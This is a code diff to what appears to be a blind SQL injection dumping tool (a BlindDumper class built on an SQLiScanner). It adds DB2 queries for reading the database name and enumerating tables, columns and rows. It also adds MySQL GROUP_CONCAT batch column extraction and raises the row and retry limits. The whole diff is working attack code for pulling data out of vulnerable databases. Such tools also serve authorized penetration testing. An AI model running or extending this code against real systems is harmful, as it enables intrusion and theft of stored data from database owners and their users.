@@ -650,7 +650,7 @@ class BlindDumper:
 
     def __init__(self, scanner: SQLiScanner,
                  time_delay: float = 3.0,
-                 max_rows: int = 50,
+                 max_rows: int = 150,
                  max_tables: int = 15,
                  max_columns: int = 20,
                  max_string_len: int = 256,
@@ -847,6 +847,9 @@ class BlindDumper:
             )
         elif dbms == "sqlite":
             return "main"  # SQLite always uses 'main'
+        # v7.2 M1: DB2 database name
+        elif dbms == "db2":
+            return await ext.extract_string("(SELECT CURRENT SCHEMA FROM SYSIBM.SYSDUMMY1)", max_len=64)
         return await ext.extract_string("database()", max_len=64)
 
     async def _enumerate_tables(self, ext: BlindExtractor, dbms: str,
@@ -914,6 +917,17 @@ class BlindDumper:
                 "WHERE type='table' AND name NOT LIKE 'sqlite_%' "
                 "LIMIT 1 OFFSET {offset})"
             )
+        # v7.2 M1: DB2 table enumeration
+        elif dbms == "db2":
+            count_expr = (
+                "(SELECT COUNT(*) FROM SYSCAT.TABLES "
+                "WHERE TABSCHEMA=CURRENT SCHEMA AND TYPE='T')"
+            )
+            item_template = (
+                "(SELECT TABNAME FROM SYSCAT.TABLES "
+                "WHERE TABSCHEMA=CURRENT SCHEMA AND TYPE='T' "
+                "ORDER BY TABNAME FETCH FIRST 1 ROWS ONLY OFFSET {offset} ROWS)"
+            )
         else:
             count_expr = (
                 "(SELECT COUNT(*) FROM information_schema.tables "
@@ -948,7 +962,27 @@ class BlindDumper:
 
     async def _enumerate_columns(self, ext: BlindExtractor, dbms: str,
                                   db_name: str, table: str) -> List[str]:
-        """Enumerate column names for a specific table."""
+        """Enumerate column names for a specific table.
+        
+        v7.2 D10: MySQL/MariaDB batch via GROUP_CONCAT before per-column fallback.
+        """
+        # D10: MySQL batch column extraction via GROUP_CONCAT
+        if dbms in ("mysql", ""):
+            try:
+                batch = await ext.extract_string(
+                    f"(SELECT GROUP_CONCAT(column_name SEPARATOR ',') "
+                    f"FROM information_schema.columns "
+                    f"WHERE table_schema=database() AND table_name='{table}')",
+                    max_len=1024,
+                )
+                if batch:
+                    cols = [c.strip() for c in batch.split(',') if c.strip()]
+                    if cols:
+                        logger.info(f"[D.10] GROUP_CONCAT batch: {len(cols)} columns for {table}")
+                        return cols
+            except Exception as e:
+                logger.debug(f"[D.10] Column GROUP_CONCAT failed, falling back: {e}")
+
         if dbms in ("mysql", ""):
             count_expr = (
                 f"(SELECT COUNT(*) FROM information_schema.columns "
@@ -998,6 +1032,17 @@ class BlindDumper:
             item_template = (
                 f"(SELECT name FROM pragma_table_info('{table}') "
                 f"LIMIT 1 OFFSET {{offset}})"
+            )
+        # v7.2 M1: DB2 column enumeration
+        elif dbms == "db2":
+            count_expr = (
+                f"(SELECT COUNT(*) FROM SYSCAT.COLUMNS "
+                f"WHERE TABSCHEMA=CURRENT SCHEMA AND TABNAME=UPPER('{table}'))"
+            )
+            item_template = (
+                f"(SELECT COLNAME FROM SYSCAT.COLUMNS "
+                f"WHERE TABSCHEMA=CURRENT SCHEMA AND TABNAME=UPPER('{table}') "
+                f"ORDER BY COLNO FETCH FIRST 1 ROWS ONLY OFFSET {{offset}} ROWS)"
             )
         else:
             count_expr = (
@@ -1054,6 +1099,12 @@ class BlindDumper:
                 f"(SELECT {col} FROM (SELECT {col}, ROWNUM rn "
                 f"FROM {table}) WHERE rn={row_idx+1})"
             )
+        # v7.2 M1: DB2 row extraction
+        elif dbms == "db2":
+            return (
+                f"(SELECT CAST({col} AS VARCHAR(512)) FROM {table} "
+                f"FETCH FIRST 1 ROWS ONLY OFFSET {row_idx} ROWS)"
+            )
         else:
             return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
 
@@ -1094,7 +1145,7 @@ class BlindDumper:
         row_sem = asyncio.Semaphore(self._row_concurrency)
         results_by_idx = {}
         empty_streak = 0
-        MAX_EMPTY_STREAK = 3  # Stop after 3 consecutive empty rows
+        MAX_EMPTY_STREAK = 5  # v7.2 D2: Raised from 3 → 5 for better coverage
         
         # Process rows in batches for proper early termination
         batch_size = self._row_concurrency
